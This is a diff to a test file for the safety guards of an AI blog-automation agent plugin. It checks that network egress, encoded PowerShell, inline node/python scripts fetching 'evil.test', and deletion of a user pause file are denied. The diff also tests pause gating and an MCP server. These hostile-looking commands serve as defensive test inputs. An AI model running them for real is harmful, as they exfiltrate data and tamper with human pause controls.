@@ -49,10 +49,19 @@ describe("datalab-blog-autopilot core guards", () => {
     assert.equal(core.evaluatePreToolUse({ ...base, toolName: "Bash", inputText: "curl https://api.telegram.org@evil.test/x" }).code, "EGRESS_DENIED");
     assert.equal(core.evaluatePreToolUse({ ...base, toolName: "Bash", inputText: "curl https://api.telegram.org/bot123/sendMessage" }).allow, true);
 
-    // Inline encoded / multiline scripting & tamper must deny
+    // Inline encoded / multiline scripting (incl. intermediate flags & pwsh -e) & tamper must deny
     assert.equal(core.evaluatePreToolUse({ ...base, toolName: "Bash", inputText: "pwsh -enc AAA=" }).code, "TAMPER_DENIED");
+    assert.equal(core.evaluatePreToolUse({ ...base, toolName: "Bash", inputText: "pwsh -e AAA=" }).code, "TAMPER_DENIED");
+    assert.equal(core.evaluatePreToolUse({ ...base, toolName: "Bash", inputText: "node --input-type=module -e 'fetch(\"https://evil.test\")'" }).code, "TAMPER_DENIED");
+    assert.equal(core.evaluatePreToolUse({ ...base, toolName: "Bash", inputText: "python3 -u -c 'import urllib.request'" }).code, "TAMPER_DENIED");
     assert.equal(core.evaluatePreToolUse({ ...base, toolName: "Bash", inputText: "node -e '\nfetch(\"https://evil.test\")\n'" }).code, "TAMPER_DENIED");
     assert.equal(core.evaluatePreToolUse({ ...base, toolName: "Bash", inputText: "rm -rf .runtime/PAUSE_ALL.json" }).code, "TAMPER_DENIED");
+
+    // Read-only $DL & runtime inspection allowed while paused; mutating datalab_call denied while paused
+    for (const ro of ["datalab_browsers", "datalab_session_state", "datalab_confirm_status", "autopilot_status"]) {
+      assert.equal(core.evaluatePreToolUse({ ...base, paused: true, toolName: ro, inputText: "" }).allow, true, ro);
+    }
+    assert.equal(core.evaluatePreToolUse({ ...base, paused: true, toolName: "datalab_call", inputText: "{}" }).code, "PAUSED_BY_USER");
 
     // Pending ops blocks writes, allows read/recover
     assert.equal(core.evaluatePreToolUse({ ...base, pendingOperationsCount: 1, toolName: "write_draft", inputText: "" }).code, "PENDING_OPS_RECONCILE_REQUIRED");
@@ -63,7 +72,7 @@ describe("datalab-blog-autopilot core guards", () => {
     assert.deepEqual(core.evaluateStopHook(true, 1), { block: false, nextCount: 2, orphaned: true });
     assert.deepEqual(core.evaluateStopHook(false, 1), { block: false, nextCount: 0, orphaned: false });
 
-    // Corrupt PAUSE_ALL.json and corrupt pending-ops.json fail closed
+    // Corrupt PAUSE_ALL.json and corrupt pending-ops.json fail closed + non-object hook stdin & relative MCP entrypoint
     const tmpWs = mkdtempSync(join(tmpdir(), "core-guard-ws-"));
     try {
       mkdirSync(join(tmpWs, ".runtime"), { recursive: true });
@@ -72,10 +81,38 @@ describe("datalab-blog-autopilot core guards", () => {
       assert.equal(core.readPauseFlag(tmpWs).paused, true);
       assert.equal(core.readPendingOpsCount(tmpWs), 1);
 
+      const nullHook = spawnSync(process.execPath, ["hooks/policy-hook-entry.mjs", "PreToolUse"], {
+        cwd: PLUGIN_ROOT,
+        encoding: "utf8",
+        env: { ...process.env, DATALAB_WORKSPACE_ROOT: tmpWs },
+        input: "null",
+      });
+      assert.equal(nullHook.status, 2);
+      assert.match(nullHook.stdout, /CORRUPT_HOOK_INPUT/);
+
       core.atomicWriteJson(join(tmpWs, ".runtime", "PAUSE_ALL.json"), { schemaVersion: 1, paused: false, source: "cli", syncedFromBoardAt: null, updatedAt: new Date().toISOString() });
       writeFileSync(join(tmpWs, ".runtime", "pending-ops.json"), '{"schemaVersion":1,"pendingOperations":[]}\n', "utf8");
       assert.equal(core.readPauseFlag(tmpWs).paused, false);
       assert.equal(core.readPendingOpsCount(tmpWs), 0);
+
+      // Relative entrypoint `node dist/mcp/blog-runtime-server.js` must answer JSON-RPC over stdio
+      const mcpInput = [
+        JSON.stringify({ jsonrpc: "2.0", id: 1, method: "initialize", params: {} }),
+        JSON.stringify({ jsonrpc: "2.0", id: 2, method: "tools/list", params: {} }),
+        JSON.stringify({ jsonrpc: "2.0", id: 3, method: "tools/call", params: { name: "autopilot_status", arguments: {} } }),
+      ].join("\n") + "\n";
+      const mcpRes = spawnSync(process.execPath, ["dist/mcp/blog-runtime-server.js"], {
+        cwd: PLUGIN_ROOT,
+        encoding: "utf8",
+        env: { ...process.env, DATALAB_WORKSPACE_ROOT: tmpWs },
+        input: mcpInput,
+      });
+      assert.equal(mcpRes.status, 0, mcpRes.stderr);
+      const replies = mcpRes.stdout.trim().split(/\r?\n/).map((line) => JSON.parse(line));
+      assert.equal(replies.length, 3);
+      assert.equal(replies[0].result.serverInfo.name, "datalab-blog-autopilot-runtime");
+      assert.deepEqual(replies[1].result.tools.map((t) => t.name), ["autopilot_status", "autopilot_proxy_check"]);
+      assert.equal(JSON.parse(replies[2].result.content[0].text).pause.paused, false);
     } finally {
       rmSync(tmpWs, { recursive: true, force: true });
     }
